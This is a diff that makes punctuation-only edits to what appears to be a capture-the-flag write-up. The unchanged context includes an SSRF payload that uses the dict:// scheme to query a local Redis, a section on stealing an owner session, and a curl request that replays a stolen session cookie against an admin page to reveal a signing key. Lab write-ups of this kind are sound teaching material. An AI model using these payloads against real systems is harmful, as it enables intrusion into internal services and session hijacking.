@@ -49,7 +49,7 @@ dict://   -> ALLOWED
 
 ```bash
 --data-raw '{"url":"dict://0:6379/info"}'
-# => redis_version:8.0.2  — a Redis runs on 127.0.0.1:6379
+# => redis_version:8.0.2  (a Redis runs on 127.0.0.1:6379)
 ```
 
 ### 3. Redis SSRF: stealing the owner session
@@ -73,7 +73,7 @@ curl -s -b "sid=adm_f2...e" "$BASE/admin.php"
 ```
 
 ```
-Workspace administration — Signed in as the workspace owner.
+Workspace administration. Signed in as the workspace owner.
 Root signing key:
 WEBVERSE{REDACTED}
 ```
